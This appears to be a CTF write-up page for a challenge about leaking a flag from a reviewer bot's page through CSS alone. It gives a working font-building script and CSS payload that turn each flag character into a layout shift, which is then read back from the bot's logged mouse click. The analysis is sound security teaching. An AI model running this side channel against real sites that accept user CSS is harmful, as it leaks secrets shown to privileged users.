@@ -1,0 +1,576 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>CSS Ligature-Based Data Exfiltration</title>
+<link rel="stylesheet" href="../../assets/style.css">
+<link rel="stylesheet" href="../../assets/highlight.css">
+</head>
+<body>
+<div class="sidebar-backdrop" onclick="document.body.classList.remove('menu-open')"></div>
+<div class="app">
+  <nav class="sidebar">
+    <h2><a href="../../index.html">Home</a></h2>
+    <details class="nav-folder" open><summary><span class="folder"></span>CTFS</summary><div class="nav-children"><details class="nav-folder"><summary><span class="folder"></span><a class="folder-link" href="../../ctfs/nitectf/index.html">niteCTF</a></summary><div class="nav-children"><a class="nav-item" href="../../ctfs/nitectf/curator-bot.html">Curator Bot</a></div></details><details class="nav-folder" open><summary><span class="folder"></span><a class="folder-link" href="../../ctfs/bsidectf/index.html">BsideCtf</a></summary><div class="nav-children"><a class="nav-item" href="../../ctfs/bsidectf/lfi-idor.html">LFI to IDOR</a><a class="nav-item" href="../../ctfs/bsidectf/ssti-query-params.html">SSTI filter bypass</a><a class="nav-item" href="../../ctfs/bsidectf/orderby-oracle.html">ORDER BY oracle</a><a class="nav-item" href="../../ctfs/bsidectf/prisma-oracle.html">Prisma filter oracle</a><a class="nav-item active" href="../../ctfs/bsidectf/cursor-parallax.html">CSS Ligature Leak</a></div></details></div></details>
+    <details class="nav-folder"><summary><span class="folder"></span><a class="folder-link" href="../../htb/index.html">HTB</a></summary><div class="nav-children"><a class="nav-item" href="../../htb/trea-portal.html">Trea Portal</a><a class="nav-item" href="../../htb/secure-note.html">Secure Note</a></div></details>
+  </nav>
+  <div class="main">
+    <div class="topbar">
+      <button onclick="document.body.classList.toggle('menu-open')" aria-label="Open menu">Menu</button>
+      <span class="tb-title">CSS Ligature-Based Data Exfiltration</span>
+    </div>
+    <div class="content">
+<h1 class="small">CSS Ligature-Based Data Exfiltration</h1>
+<p class="challenge">A CSS-only side channel: encode the flag’s next letter as a layout shift, then read the shift back from a moderation bot’s logged mouse click.</p>
+<div class="tabs"><button type="button" class="tab active" data-tab="analysis">Analysis</button><button type="button" class="tab" data-tab="source">Source Code</button></div>
+<div class="panel" data-panel="analysis">
+<div class="part" style="border-left-color:#fcd34d">
+<h2>Summary</h2>
+<p>This challenge is a video-sharing site ("Atlas Studio") where creators can upload videos, write custom CSS "themes" for how their video looks, and submit videos for editorial review. A headless-browser bot logs in as a reviewer and visits the review page for each submitted video.</p>
+<p>The flag is printed in plain text on that review page — but only the bot, acting as the reviewer, is ever allowed to see it. We can never load that page ourselves.</p>
+<p>The bug: the reviewer’s page lets us load our own CSS on it, as the video’s "theme", but blocks all JavaScript. Pure CSS can’t read text and can’t send custom network requests, so it looks like a dead end — but CSS can change the page’s layout, and the bot’s mouse always clicks the exact same pixel on screen. By making our CSS shift the video player sideways by an amount that depends on the flag’s next letter, we turn "which letter comes next" into "where did the mouse end up inside the player" — and that position gets logged in our own analytics, which we are allowed to see. We read it back, decode one letter by its width, and repeat until we have the whole flag.</p>
+<p>No JavaScript execution and no direct network exfiltration are needed anywhere in this exploit.</p>
+</div>
+<div class="part" style="border-left-color:#9333ea">
+<h2>Code Review</h2>
+<h2 class="sub-h">1. Where the flag actually lives</h2>
+<p>The flag only ever appears in one place in the whole app: the reviewer’s page.</p>
+<pre class="code">@app.<span class="tok-f">get</span>(<span class="tok-s">'/moderation/{job_id}'</span>, response_class=HTMLResponse)
+def <span class="tok-f">moderation</span>(request:Request, job_id:str):
+    <span class="tok-k">if</span> not <span class="tok-f">is_reviewer</span>(request):
+        raise <span class="tok-f">HTTPException</span>(<span class="tok-n">404</span>)
+    ...
+    response = <span class="tok-f">page</span>(request, <span class="tok-s">'moderation.html'</span>, video=video, job=job, flag=FLAG, frame_url=frame_url)</pre>
+<p><code>is_reviewer()</code> checks for a secret cookie only the bot has. So this page — and the flag inside it — is only ever rendered for the bot, never for us directly.</p>
+<p>Inside the template, the flag is just plain text:</p>
+<pre class="code">&lt;span <span class="tok-k">class</span>=<span class="tok-s">"audit-mark"</span>&gt;{{flag}}&lt;/span&gt;</pre>
+<p>Next to it sits the actual submitted video, shown in an iframe:</p>
+<pre class="code">&lt;action-text-attachment sgid=<span class="tok-s">"{{video.attachment_sgid}}"</span>&gt;
+  &lt;iframe src=<span class="tok-s">"{{frame_url}}"</span>&gt;&lt;/iframe&gt;
+&lt;/action-text-attachment&gt;</pre>
+<p>This page also sends a very strict Content-Security-Policy header that blocks all JavaScript and all outgoing network requests (<code>connect-src 'none'</code>), but allows CSS and fonts from the app’s own domain. That one allowance is the entire crack we use.</p>
+<p class="label">The CSP profile</p>
+<pre class="code">default-src 'none';       <span class="tok-c"># deny-by-default baseline</span>
+script-src 'none';        <span class="tok-c"># NO JavaScript at all. Not inline, not eval, not even a javascript: URI. Full stop.</span>
+style-src 'self';         <span class="tok-c"># stylesheets/inline styles only from the app's own origin</span>
+font-src 'self';          <span class="tok-c"># fonts only from the app's own origin</span>
+img-src 'self';           <span class="tok-c"># images only from the app's own origin</span>
+connect-src 'none';       <span class="tok-c"># no fetch/XHR/WebSocket/EventSource at all, even same-origin</span>
+media-src 'none';
+worker-src 'none';
+frame-src {player};       <span class="tok-c"># iframe can only point to the player origin</span>
+object-src 'none';
+base-uri 'none';
+form-action 'none';       <span class="tok-c"># even forms can't submit anywhere</span>
+frame-ancestors 'none';   <span class="tok-c"># this page itself can't be framed</span></pre>
+<div class="note">Our only route in: <code>style-src 'self'</code> — stylesheets and inline styles from the app’s own origin.</div>
+<h2 class="sub-h">2. The CSS that loads on the reviewer’s page</h2>
+<pre class="code">&lt;link rel=<span class="tok-s">"stylesheet"</span> href=<span class="tok-s">"/assets/theme/{{video.id}}.css"</span>&gt;</pre>
+<p>Every time the reviewer’s page is built, it automatically loads a CSS file named after whichever video is being reviewed. That CSS comes from a column in the database:</p>
+<pre class="code">@app.<span class="tok-f">get</span>(<span class="tok-s">'/assets/theme/{video_id}.css'</span>)
+def <span class="tok-f">theme_css</span>(request:Request, video_id:int):
+    <span class="tok-f">review_asset_access</span>(request, video_id)
+    row = db.<span class="tok-f">one</span>(<span class="tok-s">'SELECT theme FROM videos WHERE id=?'</span>, (video_id,))
+    <span class="tok-k">return</span> <span class="tok-f">Response</span>(row[<span class="tok-s">'theme'</span>], media_type=<span class="tok-s">'text/css'</span>)</pre>
+<p>The SQL is as plain as it looks: it just fetches the <code>theme</code> text column for that video and sends it back as a real .css file, byte for byte, with no filtering at all.</p>
+<h2 class="sub-h">3. The bot’s review visit, step by step</h2>
+<p>When we submit a video, a worker bot picks it up and does the following, from <code>bot.py</code>:</p>
+<ol style="margin:0 0 1rem;padding-left:1.3rem;line-height:1.8;color:#d9d5e3">
+<li>Opens a real Chromium browser with the reviewer’s login cookie.</li>
+<li>Visits /moderation/&lt;job_id&gt; — our theme CSS loads automatically, just like it would for any browser loading any webpage.</li>
+<li>Waits for the embedded video iframe to appear.</li>
+<li>Moves the mouse along a fixed path and clicks at the exact same pixel every single time.</li>
+</ol>
+<pre class="code"><span class="tok-k">await</span> page.mouse.<span class="tok-f">move</span>(<span class="tok-n">146</span>, <span class="tok-n">174</span>)
+<span class="tok-k">await</span> page.mouse.<span class="tok-f">move</span>(<span class="tok-n">926</span>, <span class="tok-n">463</span>, steps=<span class="tok-n">24</span>)
+<span class="tok-k">await</span> page.mouse.<span class="tok-f">move</span>(<span class="tok-n">900</span>, <span class="tok-n">466</span>, steps=<span class="tok-n">7</span>)
+<span class="tok-k">await</span> page.mouse.<span class="tok-f">click</span>(<span class="tok-n">900</span>, <span class="tok-n">466</span>)</pre>
+<p>That hardcoded click position — always (900, 466) — is the key to the whole exploit.</p>
+<h2 class="sub-h">4. How we get our CSS into the database</h2>
+<p>The theme is just a normal form field, saved with a normal POST request:</p>
+<pre class="code">@app.<span class="tok-f">post</span>(<span class="tok-s">'/studio/videos/{video_id}/theme'</span>)
+def <span class="tok-f">save_theme</span>(request:Request, video_id:int, theme:str=<span class="tok-f">Form</span>(<span class="tok-s">''</span>)):
+    <span class="tok-f">require_csrf</span>(request)
+    who, v = <span class="tok-f">owned_video</span>(request, video_id)
+    db.<span class="tok-f">execute</span>(<span class="tok-s">'UPDATE videos SET theme=? WHERE id=?'</span>, (theme, video_id))</pre>
+<p>Whatever text we type into our own video’s "Custom stylesheet" box gets written, unmodified, straight into that <code>theme</code> column — which is exactly the file the bot loads a few steps later.</p>
+</div>
+<div class="part" style="border-left-color:#7e22ce">
+<h2>The Idea Behind the Exploit</h2>
+<p>We can’t read the flag. We can’t run JavaScript. We can’t send a custom network request. All we can do is style the page. So the question becomes: can styling alone make something measurable happen, that depends on the secret text?</p>
+<h2 class="sub-h">Method 1 — the dead end: CSS font tricks to "fetch" a URL</h2>
+<p>The classic CSS-only data-leak trick is: define a custom font with @font-face, make the font only load if a specific letter is present in the text, using unicode-range, and see whether the browser tried to fetch that font’s URL.</p>
+<pre class="code">@font-face {
+  font-family: <span class="tok-s">"leak-a"</span>;
+  src: url(/watch/<span class="tok-n">2</span>);     <span class="tok-c">/* a URL that, if hit, is supposed to prove 'a' is present */</span>
+  unicode-range: U+<span class="tok-n">0061</span>;    <span class="tok-c">/* only loads if the text contains the letter 'a' */</span>
+}</pre>
+<p>This looked promising, because when we watch a video the view count increases, and we can see that ourselves. We noticed that each time we submit a review the watch count goes up by one, and that fetching /watch/&lt;vid_id&gt; would increase the view count as well.</p>
+<p>The idea was to create two videos. In the first video, we put our CSS like this, pointing the font’s src at the second video, so that if the bot ever fetches it, the second video’s view count goes up:</p>
+<pre class="code">@font-face {
+  font-family: <span class="tok-s">"leak-a"</span>;
+  src: url(/watch/<span class="tok-n">2</span>);     <span class="tok-c">/* fetch the 2nd video and increase its view count by 1 */</span>
+  unicode-range: U+<span class="tok-n">0061</span>;  <span class="tok-c">/* only loads if the text contains the letter 'a' */</span>
+}</pre>
+<p>If we submit a review for the first video, when the bot fetches the moderation page, this CSS would send the bot’s browser to /watch/2 and bump the count for the second video.</p>
+<p>This didn’t work, because the view count isn’t actually bumped by the /watch/{id} route itself. We checked the code: /watch/{id} just renders a page with an iframe pointing to /embed/{id}?ticket=.... The real counter only gets written when real JavaScript on that embed page runs and calls /telemetry, which is what writes a row into the engagement_events table. That’s literally what "views" counts.</p>
+<p>When we visit /watch/2 manually in our own browser, our browser does the whole thing: it loads the page, sees the iframe, loads the iframe, runs its JS, and that JS sends the beacon. That’s why the count goes up when we do it ourselves.</p>
+<p>But when the @font-face src: url(/watch/2) fires, the browser isn’t loading a page — it’s just fetching some bytes and trying to read them as a font file. It never parses the response as HTML, never renders the iframe inside it, and never runs any JS. So the beacon never fires, and the counter never moves, no matter whether the letter is actually present.</p>
+<div class="note">CSS alone can fire the request, but firing it doesn’t trigger the one thing, the JS beacon, that actually writes anything observable. This method is dead on arrival.</div>
+<h2 class="sub-h">Method 2 — the one that worked: turning a letter into a mouse position</h2>
+<p>First, we need to understand how the cursor ends up at a certain position. Before getting into letters and fonts at all, let’s look at the mechanics of the page itself: why does the bot’s click end up recorded at one number instead of another, and what actually controls that number?</p>
+<p>Everything to the left of the flag’s box, padding, hidden labels and so on, always takes up the same fixed amount of space. We call this the baseline. Right after that comes the flag’s box, whose width can change. Right after that comes the video player iframe, whose own width never changes. The bot’s click always lands at the same fixed spot on the page, 900, as shown in bot.py:</p>
+<pre class="code"><span class="tok-k">await</span> page.<span class="tok-f">goto</span>(f<span class="tok-s">'{BOT_ORIGIN}/moderation/{job_id}'</span>, wait_until=<span class="tok-s">'networkidle'</span>, timeout=<span class="tok-n">15000</span>)
+<span class="tok-k">await</span> page.<span class="tok-f">locator</span>(<span class="tok-s">'action-text-attachment iframe'</span>).<span class="tok-f">wait_for</span>(state=<span class="tok-s">'visible'</span>, timeout=<span class="tok-n">5000</span>)
+<span class="tok-k">await</span> page.<span class="tok-f">evaluate</span>(<span class="tok-s">''</span>'() =&gt; <span class="tok-k">new</span> <span class="tok-f">Promise</span>(resolve =&gt;
+    <span class="tok-f">requestAnimationFrame</span>(() =&gt; <span class="tok-f">requestAnimationFrame</span>(resolve)))<span class="tok-s">''</span>')
+<span class="tok-k">await</span> page.mouse.<span class="tok-f">move</span>(<span class="tok-n">146</span>, <span class="tok-n">174</span>)
+<span class="tok-k">await</span> page.mouse.<span class="tok-f">move</span>(<span class="tok-n">926</span>, <span class="tok-n">463</span>, steps=<span class="tok-n">24</span>)
+<span class="tok-k">await</span> page.mouse.<span class="tok-f">move</span>(<span class="tok-n">900</span>, <span class="tok-n">466</span>, steps=<span class="tok-n">7</span>)
+<span class="tok-k">await</span> page.mouse.<span class="tok-f">click</span>(<span class="tok-n">900</span>, <span class="tok-n">466</span>)
+<span class="tok-k">await</span> page.<span class="tok-f">wait_for_timeout</span>(<span class="tok-n">850</span>)</pre>
+<p>So the cursor’s position inside the iframe is found by subtracting the iframe’s left edge, baseline plus flag width, from the fixed click position, 900:</p>
+<pre class="code">iframe's left edge   =  baseline + flag's width
+cursor inside iframe =  900 - (iframe's left edge)</pre>
+<p>This is the actual coordinate that gets saved into our analytics CSV. If the flag’s width gets bigger, the iframe’s left edge moves further to the right, and since we’re subtracting a bigger number from the same fixed 900, the recorded cursor value inside the iframe ends up lower than usual.</p>
+<div class="diagram" style="background:#0b0714;border:1px solid var(--line);border-radius:12px;padding:1.2rem;margin:1rem 0;overflow-x:auto"><svg viewBox="0 0 1500 980" xmlns="http://www.w3.org/2000/svg" style="width:100%;height:auto;display:block" font-family="ui-monospace,Menlo,Consolas,monospace">
+<defs>
+  <marker id="arrowL" markerWidth="10" markerHeight="10" refX="8" refY="5" orient="auto"><path d="M9,1 L2,5 L9,9" fill="none" stroke="#4ade80" stroke-width="2"/></marker>
+  <marker id="arrowR" markerWidth="10" markerHeight="10" refX="2" refY="5" orient="auto"><path d="M1,1 L8,5 L1,9" fill="none" stroke="#4ade80" stroke-width="2"/></marker>
+</defs>
+
+<text x="30" y="50" font-size="33" font-weight="700" fill="#fcd34d">Scenario A — next letter = "a"  (glyph width = 20px)</text>
+<text x="346.0" y="102" font-size="20"  fill="#fcd34d" text-anchor="middle">.audit-mark (flag text)</text>
+<text x="346.0" y="128" font-size="20" font-weight="700" fill="#fcd34d" text-anchor="middle">width = 20px</text>
+<text x="362.0" y="150" font-size="23" font-weight="700" fill="#7fdbff" text-anchor="middle">iframe_x = 336 + 20 = 356</text>
+<rect x="30" y="182" width="300" height="140" fill="#26222e" stroke="#4c3a66" stroke-width="2"/>
+<text x="180.0" y="234.0" font-size="23" fill="#eeeaf6" text-anchor="middle">fixed layout</text>
+<text x="180.0" y="260.0" font-size="23" fill="#eeeaf6" text-anchor="middle">(padding, hidden labels)</text>
+<text x="180.0" y="288.0" font-size="24" font-weight="700" fill="#fcd34d" text-anchor="middle">= 336px always</text>
+<rect x="330" y="182" width="32.0" height="140" fill="#7e22ce66" stroke="#fcd34d" stroke-width="2"/>
+<rect x="362.0" y="182" width="928.0" height="140" fill="#9333ea33" stroke="#a78bfa" stroke-width="2"/>
+<text x="826.0" y="242.0" font-size="25" fill="#eeeaf6" text-anchor="middle">video iframe</text>
+<text x="826.0" y="272.0" font-size="23" fill="#a19ab5" text-anchor="middle">(fixed width 580px)</text>
+<line x1="1290" y1="87" x2="1290" y2="407" stroke="#fb7185" stroke-width="3" stroke-dasharray="8,6"/>
+<text x="1290" y="137" font-size="22" font-weight="700" fill="#fb7185" text-anchor="middle">bot’s click</text>
+<text x="1290" y="164" font-size="22" font-weight="700" fill="#fb7185" text-anchor="middle">(always page x = 900)</text>
+<line x1="362.0" y1="370" x2="1290" y2="370" stroke="#4ade80" stroke-width="3" marker-start="url(#arrowL)" marker-end="url(#arrowR)"/>
+<text x="826.0" y="410" font-size="25" font-weight="700" fill="#4ade80" text-anchor="middle">cursor_x inside iframe = 900 − 356 = 544</text>
+<text x="30" y="522" font-size="33" font-weight="700" fill="#fcd34d">Scenario B — calibration test</text>
+<text x="445.0" y="574" font-size="20"  fill="#fcd34d" text-anchor="middle">.audit-mark (flag text)</text>
+<text x="445.0" y="600" font-size="20" font-weight="700" fill="#fcd34d" text-anchor="middle">width = 200px (every candidate forced)</text>
+<text x="560.0" y="622" font-size="23" font-weight="700" fill="#7fdbff" text-anchor="middle">iframe_x = 336 + 200 = 536</text>
+<rect x="30" y="654" width="300" height="140" fill="#26222e" stroke="#4c3a66" stroke-width="2"/>
+<text x="180.0" y="706.0" font-size="23" fill="#eeeaf6" text-anchor="middle">fixed layout</text>
+<text x="180.0" y="732.0" font-size="23" fill="#eeeaf6" text-anchor="middle">(padding, hidden labels)</text>
+<text x="180.0" y="760.0" font-size="24" font-weight="700" fill="#fcd34d" text-anchor="middle">= 336px always</text>
+<rect x="330" y="654" width="230.00000000000003" height="140" fill="#7e22ce66" stroke="#fcd34d" stroke-width="2"/>
+<rect x="560.0" y="654" width="730.0" height="140" fill="#9333ea33" stroke="#a78bfa" stroke-width="2"/>
+<text x="925.0" y="714.0" font-size="25" fill="#eeeaf6" text-anchor="middle">video iframe</text>
+<text x="925.0" y="744.0" font-size="23" fill="#a19ab5" text-anchor="middle">(fixed width 580px)</text>
+<line x1="1290" y1="559" x2="1290" y2="879" stroke="#fb7185" stroke-width="3" stroke-dasharray="8,6"/>
+<text x="1290" y="609" font-size="22" font-weight="700" fill="#fb7185" text-anchor="middle">bot’s click</text>
+<text x="1290" y="636" font-size="22" font-weight="700" fill="#fb7185" text-anchor="middle">(always page x = 900)</text>
+<line x1="560.0" y1="842" x2="1290" y2="842" stroke="#4ade80" stroke-width="3" marker-start="url(#arrowL)" marker-end="url(#arrowR)"/>
+<text x="925.0" y="882" font-size="25" font-weight="700" fill="#4ade80" text-anchor="middle">cursor_x inside iframe = 900 − 536 = 364</text>
+</svg></div>
+<h2 class="sub-h">Decoding a character from how much the cursor moved</h2>
+<p>We build a tiny custom font, a .ttf file, which acts like a dictionary: for each possible next character, it says exactly how wide the flag box should become if that character is the real one. For example: if the character is "a", the flag box becomes 20px wide. If it’s "b", 32px. If it’s "c", 44px. Each letter adds 12px more than the one before it, all the way through every letter a–z, every digit 0–9, underscore, and finally the closing brace.</p>
+<p>Each rule is actually built as prefix + candidate, not just the candidate alone. The flag’s text isn’t one letter, it’s the whole string, something like shellmates{H4kk1nG_1s_n1c3}. Each round, we look for (prefix + next character). The prefix starts as "shellmates{". Once we find the next character, we add it to the prefix, for example "shellmates{H". In the next round the prefix becomes "shellmates{H", and we look for the one after that, repeating until the character we find is the closing brace.</p>
+<h2 class="sub-h">Calculating the formula of the moving cursor</h2>
+<p>The flag width isn’t random, it’s a straight line: start at 20 for the first character, and go up by 12 for every next candidate in our list. If we number our candidates 0, 1, 2, ... (a=0, b=1, c=2, ...), we can write the width of the characters as one formula:</p>
+<pre class="code">width = 20 + 12 x i     <span class="tok-c"># a -&gt; width 20px, b -&gt; width 32px, c -&gt; width 44px</span></pre>
+<p>Now we plug this into the cursor formula from before:</p>
+<pre class="code">cursor inside iframe = 900 - (baseline + flag's width)
+                     = 900 - baseline - 20 - 12*i</pre>
+<h2 class="sub-h">Finding the baseline</h2>
+<p>To find the baseline, we first set the flag width ourselves. We know the flag starts with "shellmates{", so we can create a .ttf where the prefix "shellmates" plus the known next character "{" always produces a width of 200px. We check the final result in events.csv, then solve for the baseline:</p>
+<pre class="code">cursor inside iframe = 900 - (baseline + flag's width)
+                 364  = 900 - baseline - 200px
+              baseline = 900 - 200 - 364
+              baseline = 336   <span class="tok-c"># found</span></pre>
+<p>Now that we have our baseline, we can finally start the attack.</p>
+</div>
+<div class="part" style="border-left-color:#fcd34d">
+<h2>Exploitation Steps (Doing It By Hand)</h2>
+<p><b>1.</b> Upload a random video to the studio.</p>
+<p><b>2.</b> Build a small custom font file, with "shellmates{" as the known prefix, where 38 ligatures encode the 38 possible next characters as 38 different pixel widths.</p>
+<p>Here’s the script that builds the .ttf file we need to upload:</p>
+<pre class="code"><span class="tok-s">""</span>"
+Builds a TTF where, for a given known prefix P, each of the <span class="tok-n">38</span> candidate
+next-characters gets its own uniquely-sized ligature glyph:
+
+    <span class="tok-f">width</span>(candidate i) = <span class="tok-n">20</span> + <span class="tok-n">12</span>*i
+
+All normal letters/digits/symbols render at ZERO width, so only the single
+ligature that actually matches the real text contributes any width at all.
+
+Usage:
+    python3 make_leak_font.py <span class="tok-s">"shellmates{"</span> leak.ttf
+<span class="tok-s">""</span>"
+<span class="tok-k">import</span> sys
+<span class="tok-k">from</span> fontTools.fontBuilder <span class="tok-k">import</span> FontBuilder
+<span class="tok-k">from</span> fontTools.pens.ttGlyphPen <span class="tok-k">import</span> TTGlyphPen
+<span class="tok-k">from</span> fontTools.feaLib.builder <span class="tok-k">import</span> addOpenTypeFeaturesFromString
+
+CANDS = <span class="tok-f">list</span>(<span class="tok-s">"abcdefghijklmnopqrstuvwxyz0123456789_}"</span>)  # <span class="tok-n">38</span> candidates, in order
+assert <span class="tok-f">len</span>(CANDS) == <span class="tok-n">38</span>
+
+UNITS_PER_EM = <span class="tok-n">1000</span>
+FONT_SIZE_PX = <span class="tok-n">16</span>
+# Font advance widths are in font units, scaled by (font-size/unitsPerEm) when
+# rendered. To make <span class="tok-s">"width in hmtx"</span> == <span class="tok-s">"width in real CSS pixels at 16px"</span>,
+# every px value must be multiplied by this factor before being stored.
+PX_TO_UNITS = UNITS_PER_EM / FONT_SIZE_PX  # = <span class="tok-n">62.5</span>
+
+
+def <span class="tok-f">px</span>(value_px: int) -&gt; int:
+    scaled = value_px * PX_TO_UNITS
+    assert scaled == <span class="tok-f">int</span>(scaled), f<span class="tok-s">"{value_px}px doesn't scale to a whole unit"</span>
+    <span class="tok-k">return</span> <span class="tok-f">int</span>(scaled)
+
+
+def <span class="tok-f">glyph_name_for_char</span>(c: str) -&gt; str:
+    # give every character a safe, unique glyph name (handles { } _ etc.)
+    <span class="tok-k">return</span> <span class="tok-s">"g_"</span> + (f<span class="tok-s">"u{ord(c):04x}"</span>)
+
+
+def <span class="tok-f">build</span>(prefix: str, out_path: str):
+    all_chars = <span class="tok-f">sorted</span>(<span class="tok-f">set</span>(prefix) | <span class="tok-f">set</span>(CANDS))
+
+    glyph_names = [<span class="tok-s">".notdef"</span>]
+    glyph_names += [<span class="tok-f">glyph_name_for_char</span>(c) for c in all_chars]
+    lig_names = [f<span class="tok-s">"lig_{i}"</span> for i in <span class="tok-f">range</span>(<span class="tok-f">len</span>(CANDS))]
+    glyph_names += lig_names
+
+    fb = <span class="tok-f">FontBuilder</span>(UNITS_PER_EM, isTTF=True)
+    fb.<span class="tok-f">setupGlyphOrder</span>(glyph_names)
+
+    # cmap: map each real character's codepoint to its (zero-width) glyph
+    cmap = {<span class="tok-f">ord</span>(c): <span class="tok-f">glyph_name_for_char</span>(c) for c in all_chars}
+    fb.<span class="tok-f">setupCharacterMap</span>(cmap)
+
+    # every glyph (including ligatures) just needs to exist; it never
+    # actually needs to draw anything visible for this attack to work
+    pen = <span class="tok-f">TTGlyphPen</span>(None)
+    empty_glyph = pen.<span class="tok-f">glyph</span>()
+    fb.<span class="tok-f">setupGlyf</span>({name: empty_glyph for name in glyph_names})
+
+    # widths: <span class="tok-n">0</span> for every normal character, <span class="tok-n">20</span>+<span class="tok-n">12</span>*i for each ligature
+    metrics = {<span class="tok-s">".notdef"</span>: (<span class="tok-n">0</span>, <span class="tok-n">0</span>)}
+    for c in all_chars:
+        metrics[<span class="tok-f">glyph_name_for_char</span>(c)] = (<span class="tok-n">0</span>, <span class="tok-n">0</span>)
+    for i in <span class="tok-f">range</span>(<span class="tok-f">len</span>(CANDS)):
+        metrics[f<span class="tok-s">"lig_{i}"</span>] = (<span class="tok-f">px</span>(<span class="tok-n">20</span> + <span class="tok-n">12</span> * i), <span class="tok-n">0</span>)
+    fb.<span class="tok-f">setupHorizontalMetrics</span>(metrics)
+
+    fb.<span class="tok-f">setupHorizontalHeader</span>(ascent=<span class="tok-n">800</span>, descent=-<span class="tok-n">200</span>)
+    fb.<span class="tok-f">setupNameTable</span>({<span class="tok-s">"familyName"</span>: <span class="tok-s">"LeakFont"</span>, <span class="tok-s">"styleName"</span>: <span class="tok-s">"Regular"</span>})
+    fb.<span class="tok-f">setupOS2</span>()
+    fb.<span class="tok-f">setupPost</span>()
+
+    # GSUB: prefix + candidate[i]  -&gt;  lig_i   (for all <span class="tok-n">38</span> candidates)
+    prefix_glyphs = [<span class="tok-f">glyph_name_for_char</span>(c) for c in prefix]
+    rules = []
+    for i, c in <span class="tok-f">enumerate</span>(CANDS):
+        seq = prefix_glyphs + [<span class="tok-f">glyph_name_for_char</span>(c)]
+        rules.<span class="tok-f">append</span>(f<span class="tok-s">"  sub {' '.join(seq)} by lig_{i};"</span>)
+
+    fea = <span class="tok-s">"languagesystem DFLT dflt;\nfeature liga {\n"</span> + <span class="tok-s">"\n"</span>.<span class="tok-f">join</span>(rules) + <span class="tok-s">"\n} liga;\n"</span>
+    <span class="tok-f">addOpenTypeFeaturesFromString</span>(fb.font, fea)
+
+    fb.<span class="tok-f">save</span>(out_path)
+
+
+<span class="tok-k">if</span> __name__ == <span class="tok-s">"__main__"</span>:
+    <span class="tok-k">if</span> <span class="tok-f">len</span>(sys.argv) != <span class="tok-n">3</span>:
+        <span class="tok-f">print</span>(<span class="tok-s">"usage: python3 make_leak_font.py &lt;known_prefix&gt; &lt;output.ttf&gt;"</span>)
+        sys.<span class="tok-f">exit</span>(<span class="tok-n">1</span>)
+    <span class="tok-f">build</span>(sys.argv[<span class="tok-n">1</span>], sys.argv[<span class="tok-n">2</span>])</pre>
+<p>We run the script like this the first time:</p>
+<pre class="code"><span class="tok-k">python3</span> make_leak_font.py "shellmates{" firstRound.ttf</pre>
+<p>Each time, we append the found character to the prefix, for example for the character "a":</p>
+<pre class="code"><span class="tok-k">python3</span> make_leak_font.py "shellmates{a" 2ndRound.ttf</pre>
+<p><b>3.</b> Upload that .ttf as a project asset in the studio.</p>
+<p><b>4.</b> Set the video’s theme, the custom stylesheet box, to CSS that loads the custom font, applies it only to the flag’s box (.audit-mark), and removes or adjusts some spacing so the width math lines up cleanly.</p>
+<pre class="code">@font-face {
+  font-family: <span class="tok-s">"LeakFont"</span>;
+  src: url(/assets/<span class="tok-n">2</span>/leak_shellmates.ttf);
+}
+<span class="tok-t">.review-audit</span> { padding-left: <span class="tok-n">260px</span> <span class="tok-k">!important</span>; }
+<span class="tok-t">.audit-inner</span> { padding-right: <span class="tok-n">0</span> <span class="tok-k">!important</span>; }
+<span class="tok-t">.audit-label</span>, <span class="tok-t">.audit-note</span> { display: none <span class="tok-k">!important</span>; }
+<span class="tok-t">.audit-mark</span> {
+  font-family: <span class="tok-s">"LeakFont"</span> <span class="tok-k">!important</span>;
+  font-size: <span class="tok-n">16px</span> <span class="tok-k">!important</span>;
+  white-space: nowrap <span class="tok-k">!important</span>;
+}</pre>
+<p><b>5.</b> Submit the "Request a review" and wait for the bot to finish.</p>
+<p><b>6.</b> Download your video’s analytics CSV for your job_id and find the recorded mouse x position from the review.</p>
+<pre class="code">cursor = 900 - baseline - width
+       = 900 - 336 - (20 + 12*i)
+       = 544 - 12*i
+     i = (544 - x) / 12</pre>
+<p>We substitute x with the result, find i, then look up the letter at position i in our candidate list.</p>
+<p><b>7.</b> Add that letter onto the known prefix, and go back to step 2 with the new, longer prefix. Stop once the decoded letter is the closing brace, the known prefix is now the complete flag.</p>
+</div>
+<div class="part" style="border-left-color:#9333ea">
+<h2>Full Automation (Python)</h2>
+<p>Two scripts do the whole thing. <code>make_leak_font.py</code> builds the custom .ttf font for any given known prefix. <code>solve.py</code> logs in with your session cookie and runs the entire loop automatically: it builds the font, uploads it, sets the theme, submits for review, waits for the bot, reads the analytics CSV, decodes the next letter, and repeats until it hits the closing brace.</p>
+<p class="label">make_leak_font.py</p>
+<pre class="code"><span class="tok-s">""</span>"
+Builds a TTF where, for a given known prefix P, each of the <span class="tok-n">38</span> candidate
+next-characters gets its own uniquely-sized ligature glyph:
+
+    <span class="tok-f">width</span>(candidate i) = <span class="tok-n">20</span> + <span class="tok-n">12</span>*i
+
+All normal letters/digits/symbols render at ZERO width, so only the single
+ligature that actually matches the real text contributes any width at all.
+
+Usage:
+    python3 make_leak_font.py <span class="tok-s">"shellmates{"</span> leak.ttf
+<span class="tok-s">""</span>"
+<span class="tok-k">import</span> sys
+<span class="tok-k">from</span> fontTools.fontBuilder <span class="tok-k">import</span> FontBuilder
+<span class="tok-k">from</span> fontTools.pens.ttGlyphPen <span class="tok-k">import</span> TTGlyphPen
+<span class="tok-k">from</span> fontTools.feaLib.builder <span class="tok-k">import</span> addOpenTypeFeaturesFromString
+
+CANDS = <span class="tok-f">list</span>(<span class="tok-s">"abcdefghijklmnopqrstuvwxyz0123456789_}"</span>)  # <span class="tok-n">38</span> candidates, in order
+assert <span class="tok-f">len</span>(CANDS) == <span class="tok-n">38</span>
+
+UNITS_PER_EM = <span class="tok-n">1000</span>
+FONT_SIZE_PX = <span class="tok-n">16</span>
+# Font widths are stored in internal <span class="tok-s">"font units"</span>, not real pixels. The browser
+# scales them by (font-size / unitsPerEm) when rendering. So to make our
+# numbers come out as REAL pixels at 16px, we must pre-scale every width.
+PX_TO_UNITS = UNITS_PER_EM / FONT_SIZE_PX  # = <span class="tok-n">62.5</span>
+
+
+def <span class="tok-f">px</span>(value_px: int) -&gt; int:
+    scaled = value_px * PX_TO_UNITS
+    assert scaled == <span class="tok-f">int</span>(scaled), f<span class="tok-s">"{value_px}px doesn't scale to a whole unit"</span>
+    <span class="tok-k">return</span> <span class="tok-f">int</span>(scaled)
+
+
